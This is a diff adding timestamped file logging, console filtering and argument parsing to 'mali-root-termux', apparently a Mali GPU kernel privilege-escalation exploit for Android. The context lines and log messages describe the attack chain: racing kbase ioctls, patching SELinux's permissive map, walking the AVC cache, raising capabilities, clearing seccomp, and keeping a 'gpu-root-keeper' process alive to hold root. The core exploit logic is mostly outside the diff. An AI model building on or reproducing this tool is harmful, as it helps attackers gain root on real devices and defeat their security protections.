@@ -85,6 +85,143 @@ static long long wall_sec(void)
 #include <time.h>
 #include <unistd.h>
 
+#include <stdarg.h>
+
+/* ---------------- ghostlock-style auto logging ----------------
+ * Full unbuffered log (with [HH:MM:SS] prefix) is always written to a file in
+ * $HOME/logs/ (override with MALI_LOG_DIR or MALI_LOG_FILE).  Console shows a
+ * clean summary with timestamps like ghostlock; pass --verbose or VERBOSE=1
+ * to print every debug line on screen as well. */
+static int g_log_fd = -1;
+static char g_log_path[512];
+static int g_console_verbose = 0;
+
+static void fmt_clock(char out[16]) {
+    long long s = wall_sec();
+    time_t t = (time_t)s;
+    struct tm tmv;
+    memset(&tmv, 0, sizeof tmv);
+    localtime_r(&t, &tmv);
+    snprintf(out, 16, "%02d:%02d:%02d", tmv.tm_hour % 24, tmv.tm_min, tmv.tm_sec);
+}
+
+static int console_interesting(const char *m) {
+    if (g_console_verbose) return 1;
+    if (strstr(m, "[***]")) return 1;
+    if (strstr(m, "[+] ")) return 1;
+    if (strstr(m, "[-]") || strstr(m, "[!]")) return 1;
+    if (strstr(m, "[run]") || strstr(m, "[ok]")) return 1;
+    if (strstr(m, "root: 6241 full chain")) return 1;
+    if (strstr(m, "running as uid=")) return 1;
+    if (strstr(m, "priming memory") || strstr(m, "settling 12s")) return 1;
+    if (strstr(m, "waiting: load")) return 1;
+    if (strstr(m, " d=") && strncmp(m, "[*] a", 5) == 0) return 1;
+    if (strstr(m, "partial state (nents")) return 1;
+    if (strstr(m, "no forged chunk")) return 1;
+    if (strstr(m, "permissive_map patched")) return 1;
+    if (strstr(m, "AVC cache walked")) return 1;
+    if (strstr(m, "cap_effective now")) return 1;
+    if (strstr(m, "setresuid32=")) return 1;
+    if (strstr(m, "seccomp clear")) return 1;
+    if (strstr(m, "forking GPU kctx keeper")) return 1;
+    if (strstr(m, "ionx-core verify")) return 1;
+    return 0;
+}
+
+static void write_full(int fd, const char *b, size_t n) {
+    size_t off = 0;
+    while (off < n) {
+        ssize_t w = write(fd, b + off, n - off);
+        if (w < 0) { if (errno == EINTR) continue; break; }
+        if (w == 0) break;
+        off += (size_t)w;
+    }
+}
+
+static int mlog_emit(const char *fmt, va_list ap) {
+    char msg[4096];
+    int n = vsnprintf(msg, sizeof msg, fmt, ap);
+    if (n < 0) return 0;
+    char clk[16];
+    fmt_clock(clk);
+    char line[4200];
+    int ln = snprintf(line, sizeof line, "[%s] %s", clk, msg);
+    if (ln <= 0) return n;
+    size_t llen = (size_t)ln < sizeof line ? (size_t)ln : sizeof line - 1;
+    if (g_log_fd >= 0) write_full(g_log_fd, line, llen);
+    if (console_interesting(msg)) write_full(STDOUT_FILENO, line, llen);
+    return n;
+}
+
+static int mlog_printf_impl(const char *fmt, ...) {
+    va_list ap; va_start(ap, fmt);
+    int r = mlog_emit(fmt, ap);
+    va_end(ap);
+    return r;
+}
+
+static int mlog_fprintf_impl(FILE *fp, const char *fmt, ...) {
+    va_list ap;
+    /* Never hijack IPC writes to the child pipe (cin): pass them straight through. */
+    if (fp != stdout && fp != stderr) {
+        va_start(ap, fmt);
+        int r = vfprintf(fp, fmt, ap);
+        va_end(ap);
+        return r;
+    }
+    va_start(ap, fmt);
+    int r = mlog_emit(fmt, ap);
+    va_end(ap);
+    return r;
+}
+
+static void init_auto_log(void) {
+    const char *env_file = getenv("MALI_LOG_FILE");
+    const char *env_dir = getenv("MALI_LOG_DIR");
+    const char *home = getenv("HOME");
+    const char *v = getenv("VERBOSE");
+    if (v && atoi(v)) g_console_verbose = 1;
+
+    time_t t = (time_t)wall_sec();
+    struct tm tmv;
+    localtime_r(&t, &tmv);
+    char stamp[32];
+    snprintf(stamp, sizeof stamp, "%04d%02d%02d-%02d%02d%02d",
+             tmv.tm_year + 1900, tmv.tm_mon + 1, tmv.tm_mday,
+             tmv.tm_hour, tmv.tm_min, tmv.tm_sec);
+
+    if (env_file && env_file[0]) {
+        snprintf(g_log_path, sizeof g_log_path, "%s", env_file);
+        g_log_fd = open(g_log_path, O_WRONLY | O_CREAT | O_APPEND | O_CLOEXEC, 0644);
+    }
+    static char home_logs[384];
+    char cand_dirs[4][384];
+    int nd = 0;
+    cand_dirs[0][0] = 0;
+    if (env_dir && env_dir[0]) snprintf(cand_dirs[nd++], 384, "%s", env_dir);
+    if (home && home[0]) {
+        snprintf(home_logs, sizeof home_logs, "%s/logs", home);
+        snprintf(cand_dirs[nd++], 384, "%s", home_logs);
+    }
+    snprintf(cand_dirs[nd++], 384, "/data/local/tmp");
+    for (int i = 0; i < nd && g_log_fd < 0; i++) {
+        if (mkdir(cand_dirs[i], 0755) != 0 && errno != EEXIST) continue;
+        snprintf(g_log_path, sizeof g_log_path, "%s/mali-root-termux-%s.log", cand_dirs[i], stamp);
+        g_log_fd = open(g_log_path, O_WRONLY | O_CREAT | O_APPEND | O_CLOEXEC, 0644);
+        if (g_log_fd >= 0) {
+            char latest[512], rel[64];
+            snprintf(latest, sizeof latest, "%s/mali-root-termux-latest.log", cand_dirs[i]);
+            snprintf(rel, sizeof rel, "mali-root-termux-%s.log", stamp);
+            unlink(latest);
+            (void)symlink(rel, latest);
+        }
+    }
+    if (g_log_fd < 0) g_log_path[0] = 0;
+}
+
+#define printf mlog_printf_impl
+#define fprintf mlog_fprintf_impl
+
 struct kbase_ioctl_version_check { uint16_t major, minor; };
 #define IOC_VERSION_CHECK _IOWR(0x80, 0, struct kbase_ioctl_version_check)
 struct kbase_ioctl_set_flags { uint32_t create_flags; };
@@ -777,7 +914,7 @@ static int send_thrash(void)
 }
 
 #define P(x) do { printf(x); fflush(stdout); } while (0)
-#define PE(x) do { printf(x); fflush(stdout); perror(""); } while (0)
+#define PE(x) do { printf("%s: %s\n", (x), strerror(errno)); fflush(stdout); } while (0)
 
 /* ---------------- kbase helpers (proven in w_race) ---------------- */
 static int submit_atom(struct base_jd_atom_v2 *a)
@@ -1574,6 +1711,7 @@ static void keep_fd_alive(int fd) {
 
 static void log_sync(void) {
     fflush(NULL);
+    if (g_log_fd >= 0) (void)fsync(g_log_fd);
     (void)fsync(STDOUT_FILENO);
 }
 
@@ -1675,8 +1813,32 @@ int main(int argc, char **argv)
         close(mali_fd);
         return code == 0x1 ? 0 : 1;
     }
-    int attempts = argc > 1 ? atoi(argv[1]) : 30;
-    int base_us = argc > 2 ? atoi(argv[2]) : 165;
+    int attempts = 30, base_us = 165, pos_n = 0;
+    for (int ai = 1; ai < argc; ai++) {
+        if (strcmp(argv[ai], "--verbose") == 0 || strcmp(argv[ai], "-v") == 0) {
+            g_console_verbose = 1;
+            continue;
+        }
+        if (strcmp(argv[ai], "--help") == 0 || strcmp(argv[ai], "-h") == 0) {
+            const char *u = "Usage: mali-root-termux [--verbose] [attempts] [base_us]\n"
+                            "  Full log auto-saved to $HOME/logs/mali-root-termux-<ts>.log\n"
+                            "  Env: MALI_LOG_DIR, MALI_LOG_FILE, VERBOSE=1\n";
+            write(1, u, strlen(u));
+            return 0;
+        }
+        if (pos_n == 0) attempts = atoi(argv[ai]);
+        else if (pos_n == 1) base_us = atoi(argv[ai]);
+        pos_n++;
+    }
+    init_auto_log();
+    printf("[run] mali-root-termux (uid=%d); full log: %s\n",
+           getuid(), g_log_fd >= 0 ? g_log_path : "(unavailable)");
+    if (argc > 1 && strcmp(argv[1], "--log-test") == 0) {
+        printf("[*] noise line that should ONLY appear in the log file (cmap VMAs: 49318 chunks)\n");
+        printf("[+] log self-test ok\n");
+        log_sync();
+        return 0;
+    }
     int delay_step = 3;
     { const char *ds = getenv("ONYX_STEP"); if (ds) delay_step = atoi(ds); }
     const char *ib = getenv("ONYX_IDBASE");
@@ -2510,6 +2672,7 @@ int main(int argc, char **argv)
                        getuid(), getgid(), (int)keeper, ionx_ok);
                 printf("[***] In Termux you can now run: sudo id   or   ~/ionx -c 'id'\n");
                 printf("[***] Do NOT kill 'gpu-root-keeper' (holds SELinux permissive memory). Reboot resets cleanly.\n");
+                printf("[run] full log saved to: %s\n", g_log_path);
                 fflush(stdout);
                 return ionx_ok ? 0 : 2;
             }
@@ -2551,6 +2714,7 @@ next:
 
     if (!got_alias) {
         printf("[-] no root after %d attempts\n", attempts);
+        printf("[run] full log saved to: %s\n", g_log_path);
         log_sync();
         if (cin) fclose(cin);
         if (cout) fclose(cout);
